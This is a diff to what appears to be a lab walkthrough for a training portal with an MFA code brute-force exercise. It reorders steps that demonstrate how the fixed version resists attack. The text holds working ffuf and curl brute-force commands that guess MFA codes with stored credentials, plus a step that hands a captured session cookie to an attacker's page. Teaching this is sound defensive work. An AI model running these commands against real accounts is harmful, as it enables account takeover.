@@ -119,15 +119,8 @@ up):
 ffuf -s -t 4 -w /opt/wordlists/codes-3.txt -u http://portal:3000/v/mfa-code-brute-force/fixed/login/code -X POST -H 'Content-Type: application/x-www-form-urlencoded' -H "Cookie: nordvik_portal_session=$(awk '$6=="nordvik_portal_session"{print $7}' ~/fixed.jar)" -d 'code=FUZZ' -mc 303
 ```
 
-and the sign-in loop finds nothing either:
-
-```attacker-terminal
-i=0; for c in $(seq -w 000 999); do [ $((i % 5)) = 0 ] && curl -s -c ~/fixed.jar -o /dev/null -X POST http://portal:3000/v/mfa-code-brute-force/fixed/login -d customer=erik.lund -d secret=lingonberry-2021; i=$((i+1)); curl -s -b ~/fixed.jar -o /dev/null -w "%{http_code} $c\n" -X POST http://portal:3000/v/mfa-code-brute-force/fixed/login/code -d code=$c | grep '^303' && break; done
-```
-
-Every sign-in gets a new code, and after the third in 15 minutes there are no more. The loop sends
-its sign-ins to `/dev/null`, so the refusal is silent here. Hand the jar's session to the attacker's
-page anyway and open it in the Victim pane:
+The jar's session is still waiting for a code. Hand it to the attacker's page and open it in the Victim
+pane:
 
 ```attacker-terminal
 /opt/tools/jar-cookie.py ~/fixed.jar nordvik_portal_session | /opt/tools/use-cookie.py mfa-code-brute-force/fixed
@@ -137,9 +130,17 @@ page anyway and open it in the Victim pane:
 phish/use-cookie-mfa-code-brute-force
 ```
 
-The portal sends the session back to the sign-in: it never got past the code. Sign in as Erik in the
-Victim pane to see the limit: "Too many sign-in attempts. Try again in 15 minutes." Fifteen guesses per
-quarter hour against a million codes.
+The portal sends the session back to the sign-in page: the five guesses used the code up, and the session
+never got past it. The sign-in loop finds nothing either:
+
+```attacker-terminal
+i=0; for c in $(seq -w 000 999); do [ $((i % 5)) = 0 ] && curl -s -c ~/fixed.jar -o /dev/null -X POST http://portal:3000/v/mfa-code-brute-force/fixed/login -d customer=erik.lund -d secret=lingonberry-2021; i=$((i+1)); curl -s -b ~/fixed.jar -o /dev/null -w "%{http_code} $c\n" -X POST http://portal:3000/v/mfa-code-brute-force/fixed/login/code -d code=$c | grep '^303' && break; done
+```
+
+Every sign-in gets a new code, and after the third in 15 minutes there are no more. The loop sends
+its sign-ins to `/dev/null`, so the refusal is silent here; sign in as Erik in the Victim pane now to
+see it: "Too many sign-in attempts. Try again in 15 minutes." Fifteen guesses per quarter hour against a
+million codes.
 
 ## Why
 
